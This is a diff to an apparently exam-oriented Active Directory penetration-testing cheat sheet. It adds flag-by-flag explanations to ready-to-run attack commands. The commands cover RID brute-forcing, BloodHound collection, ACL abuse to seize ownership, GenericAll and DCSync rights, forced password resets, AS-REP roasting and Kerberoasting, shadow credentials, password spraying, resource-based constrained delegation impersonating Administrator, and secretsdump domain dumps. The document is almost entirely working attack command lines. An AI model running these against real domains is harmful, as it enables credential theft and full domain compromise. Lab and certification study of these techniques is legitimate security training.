@@ -1123,6 +1123,8 @@ netexec smb $IP -u '' -p '' --shares
 
 # 2. User enumeration via RID brute (even with null/guest)
 #> Get the domain's user list even without a login, by brute-forcing RIDs: material for spraying and roasting
+#- --rid-brute : enumerates users by iterating RIDs (works even with a null session)
+#- --users : lists the domain users (here via the guest account)
 netexec smb $IP -u '' -p '' --rid-brute
 netexec smb $IP -u 'guest' -p '' --users
 
@@ -1144,10 +1146,19 @@ Generate the domain graph from the attacker machine and load it into BloodHound 
 ```bash
 # 1. rusthound-ce, fast collection in Rust (exam method)
 #> Fast AD graph collection (exam method): produces the zip to load into BloodHound to find the attack path
+#- rusthound-ce : BloodHound CE collector written in Rust (very fast)
+#- -i $IP : IP of the Domain Controller
+#- -u '$USER' -p '$PASS' : domain credentials
+#- -d $DOMAIN : domain name
+#- -z : compresses the output into a zip ready for BloodHound
 rusthound-ce -i $IP -u '$USER' -p '$PASS' -d $DOMAIN -z
 
 # 2. bloodhound-python, alternative that collects every collection method
 #> Python alternative that collects every method: use it if rusthound-ce isn't available
+#- -u/-p/-d : credentials and domain
+#- -ns $IP : DNS name server (the DC's IP)
+#- -c all : every collection method
+#- --zip : compresses the JSON into a single zip
 bloodhound-python -u '$USER' -p '$PASS' -d $DOMAIN -ns $IP -c all --zip
 
 # 3. Load the zip into BloodHound, mark the user as Owned and look for:
@@ -1160,14 +1171,19 @@ Full ACL chain when you hold WriteOwner/WriteDacl over a principal (exam method)
 ```bash
 # 1. Become owner of the target object (requires WriteOwner)
 #> First link of the exam's ACL chain: with WriteOwner you become the owner of the target
+#- bloodyAD : tool to query/modify AD objects over LDAP
+#- --host $IP -d $DOMAIN -u -p : DC, domain and credentials
+#- set owner <TARGET> '$USER' : sets your user as the target's owner
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' set owner <TARGET> '$USER'
 
 # 2. Grant yourself GenericAll / FullControl on the target (now requires being owner)
 #> As owner, grant yourself GenericAll: now you can fully modify it (password, SPN, keys)
+#- add genericAll <TARGET> '$USER' : adds a GenericAll (full control) ACE in your favor
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' add genericAll <TARGET> '$USER'
 
 # 3. ForceChangePassword, reset the target's password without knowing it
 #> Reset the target's password without knowing it and take over its identity (if min password age doesn't block it)
+#- set password <TARGET> 'NewP@ss123!' : sets a new password on the target
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' set password <TARGET> 'NewP@ss123!'
 
 # 4. If it fails with 'minimum password age' -> use Targeted Kerberoast instead (11.4)
@@ -1175,6 +1191,8 @@ bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' set password <TARGET> 'NewP
 
 # 5. Other useful bloodyAD abuses
 #> Other direct abuses: adding yourself to a privileged group or granting yourself DCSync rights
+#- add groupMember <GROUP> '$USER' : adds you as a member of the given group
+#- add dcsync '$USER' : grants your user the replication (DCSync) rights
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' add groupMember <GROUP> '$USER'
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' add dcsync '$USER'
 ```
@@ -1188,6 +1206,10 @@ sudo timedatectl set-ntp off; sudo rdate -n $IP   # or: sudo ntpdate $IP
 
 # 2. targetedKerberoast, sets a temporary SPN, extracts the TGS-REP hash, cleans up
 #> When a password reset is blocked (min password age): assign an SPN to the target, extract its hash and clean up
+#- targetedKerberoast.py : sets a temporary SPN, roasts, then removes the SPN
+#- -v : verbose (shows what it's doing)
+#- -d/-u/-p : domain and credentials (with GenericWrite on the target)
+#- --dc-ip $IP : IP of the Domain Controller
 python3 targetedKerberoast.py -v -d $DOMAIN -u '$USER' -p '$PASS' --dc-ip $IP
 
 # 3. Crack the Kerberos 5 TGS-REP hash (etype 23) with hashcat
@@ -1204,6 +1226,10 @@ Extracting Kerberos hashes across the whole domain:
 ```bash
 # 1. AS-REP Roasting, users with 'Do not require preauth' (no credentials needed)
 #> Users without Kerberos pre-auth hand you a crackable hash with NO credential at all: always try it with a user list
+#- impacket-GetNPUsers $DOMAIN/ : looks for accounts without Kerberos pre-auth
+#- -usersfile users.txt : user list to test
+#- -dc-ip $IP -no-pass -format hashcat : DC, no password, hashcat format
+#- netexec ldap ... --asreproast asrep.txt : same via NetExec, saves hashes to the file
 impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -dc-ip $IP -no-pass -format hashcat
 netexec ldap $IP -u '$USER' -p '$PASS' --asreproast asrep.txt
 
@@ -1213,6 +1239,9 @@ hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
 
 # 3. Kerberoasting, every account with an SPN (requires a domain user)
 #> With any domain user, request the hashes of every service account (SPN)
+#- impacket-GetUserSPNs ... -request : requests the TGS tickets of accounts with an SPN
+#- -outputfile kerb.txt : saves the hashes to the file
+#- netexec ldap ... --kerberoasting kerb.txt : same via NetExec
 impacket-GetUserSPNs $DOMAIN/'$USER':'$PASS' -dc-ip $IP -request -outputfile kerb.txt
 netexec ldap $IP -u '$USER' -p '$PASS' --kerberoasting kerb.txt
 
@@ -1230,6 +1259,10 @@ certipy shadow auto -u '$USER'@$DOMAIN -p '$PASS' -account <TARGET> -dc-ip $IP
 
 # 2. pywhisker, manual alternative (generates a .pfx)
 #> Same technique done manually: adds the key and generates a .pfx to authenticate with
+#- pywhisker : manages Shadow Credentials (msDS-KeyCredentialLink)
+#- -d/-u/-p : domain and credentials (with rights on the target)
+#- --target <TARGET> : the victim account to write the key credential onto
+#- --action add : adds the key and generates the .pfx
 pywhisker -d $DOMAIN -u '$USER' -p '$PASS' --target <TARGET> --action add
 
 # 3. Get a TGT/NT hash from the certificate
@@ -1246,6 +1279,9 @@ netexec smb $IP -u users.txt -p 'Password123!' --continue-on-success
 
 # 2. kerbrute passwordspray (quiet, via Kerberos)
 #> Spraying via Kerberos: quieter than the SMB one and doesn't lock accounts out
+#- kerbrute passwordspray : tries one password against many users via Kerberos
+#- -d $DOMAIN --dc $IP : domain and Domain Controller
+#- users.txt 'Password123!' : user list and the single password to try
 kerbrute passwordspray -d $DOMAIN --dc $IP users.txt 'Password123!'
 
 # 3. Verify credentials across multiple protocols (winrm = evil-winrm access)
@@ -1264,28 +1300,50 @@ For every relationship BloodHound highlights (the "Linux Abuse" tab), the ready-
 ```bash
 # 1. WriteOwner → become the object's owner (owneredit)
 #> First step when BloodHound shows WriteOwner: by taking ownership you can then edit its DACL
+#- owneredit.py : changes the owner of an AD object
+#- -action write : writes (applies) the change
+#- -new-owner '$USER' : the new owner (you)
+#- -target '<TARGET>' : the object to take ownership of
+#- '$DOMAIN'/'$USER':'$PASS' -dc-ip $IP : credentials and Domain Controller
 owneredit.py -action write -new-owner '$USER' -target '<TARGET>' '$DOMAIN'/'$USER':'$PASS' -dc-ip $IP
 
 # 2. WriteDacl / Owner → grant yourself FullControl on the object (dacledit)
 #> With WriteDacl (or once you're owner) write yourself a FullControl ACE: you get full control of the target
+#- dacledit.py : reads/modifies an object's DACL (its ACEs)
+#- -action write -rights FullControl : adds a full-control ACE
+#- -principal '$USER' : who to grant the right to (you)
+#- -target '<TARGET>' : the object to write the ACE on
 dacledit.py -action write -rights FullControl -principal '$USER' -target '<TARGET>' '$DOMAIN'/'$USER':'$PASS' -dc-ip $IP
 
 # 3. FullControl on an OU with inheritance, Kerberos variant (-k -no-pass)
 #> GenericAll on an OU: with -inheritance the right cascades down to every child object (users/computers inside)
+#- -inheritance : makes the ACE inheritable by the OU's child objects
+#- -target-dn '<OU_DN>' : the OU given by its Distinguished Name
+#- -k -no-pass : uses the Kerberos ticket in KRB5CCNAME instead of a password
 dacledit.py -action write -rights FullControl -inheritance -principal '$USER' -target-dn '<OU_DN>' '$DOMAIN'/'$USER' -k -no-pass -dc-ip $IP
 
 # 4. WriteDacl on the domain → grant yourself DCSync rights, then dump
 #> If you control the domain object's DACL, add replication rights and DCSync: game over
+#- -rights DCSync : adds the replication ACEs (Get-Changes / Get-Changes-All)
+#- -target-dn '<DOMAIN_DN>' : the domain object (e.g. DC=target,DC=htb)
+#- impacket-secretsdump ... -just-dc : right after, runs the DCSync
 dacledit.py -action write -rights DCSync -principal '$USER' -target-dn '<DOMAIN_DN>' '$DOMAIN'/'$USER':'$PASS' -dc-ip $IP
 impacket-secretsdump '$DOMAIN'/'$USER':'$PASS'@$IP -just-dc
 
 # 5. ForceChangePassword → reset the target's password (net rpc / rpcclient)
 #> ForceChangePassword edge: change the target's password without knowing it and use its account
+#- net rpc password '<TARGET>' 'NewP@ss123!' : sets the target's new password
+#- -U "$DOMAIN"/"$USER"%"$PASS" : your credentials (domain/user%pass format)
+#- -S $IP : server (Domain Controller) to connect to
+#- rpcclient ... setuserinfo2 <TARGET> 23 '...' : rpcclient equivalent (level 23 = password)
 net rpc password '<TARGET>' 'NewP@ss123!' -U "$DOMAIN"/"$USER"%"$PASS" -S $IP
 rpcclient -U '$DOMAIN/$USER%$PASS' $IP -c "setuserinfo2 <TARGET> 23 'NewP@ss123!'"
 
 # 6. GenericAll/AddMember on a GROUP → add yourself to the group (net rpc / bloodyAD)
 #> GenericAll/AddMembers on a privileged group: join it and inherit its rights
+#- net rpc group addmem '<GROUP>' '$USER' : adds the user to the group via RPC
+#- -U .../-S $IP : credentials and server
+#- bloodyAD ... add groupMember : same action via bloodyAD (LDAP)
 net rpc group addmem '<GROUP>' '$USER' -U "$DOMAIN"/"$USER"%"$PASS" -S $IP
 bloodyAD --host $IP -d $DOMAIN -u '$USER' -p '$PASS' add groupMember '<GROUP>' '$USER'
 
@@ -1295,6 +1353,9 @@ certipy shadow auto -u '$USER'@$DOMAIN -p '$PASS' -account '<TARGET>' -dc-ip $IP
 
 # 8. AllowedToAct (RBCD) → create a computer and configure the delegation
 #> AddAllowedToAct edge: create your own computer, authorize it to impersonate on the target and get a ticket as Administrator
+#- addcomputer.py -computer-name 'EVIL$' -computer-pass ... : creates a computer account you control
+#- rbcd.py -delegate-to <TARGET$> -delegate-from EVIL$ -action write : configures the RBCD delegation on the target
+#- getST.py -spn 'cifs/<target>' -impersonate Administrator : requests the ticket as Administrator via S4U
 addcomputer.py -computer-name 'EVIL$' -computer-pass 'Pass123!' -dc-ip $IP '$DOMAIN/$USER:$PASS'
 rbcd.py -delegate-to '<TARGET_COMPUTER$>' -delegate-from 'EVIL$' -action write '$DOMAIN/$USER:$PASS' -dc-ip $IP
 getST.py -spn 'cifs/<target.fqdn>' -impersonate Administrator -dc-ip $IP '$DOMAIN/EVIL$:Pass123!'
